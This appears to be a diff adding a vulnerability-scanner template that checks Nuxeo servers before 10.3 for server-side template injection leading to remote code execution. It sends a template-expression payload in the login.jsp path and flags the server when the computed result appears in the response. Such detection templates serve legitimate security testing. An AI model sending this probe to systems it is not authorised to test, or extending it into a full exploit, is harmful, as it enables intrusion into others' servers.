@@ -1,0 +1,21 @@
+id: nuxeo-ssti-rce
+info:
+  name: Nuxeo <10.3 - Remote Code Execution
+  severity: high
+  tags:
+  - nuxeo
+  - ssti
+  - rce
+  - bypass
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/nuxeo/login.jsp/pwn${31333333330+7}.xhtml'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '31333333337'
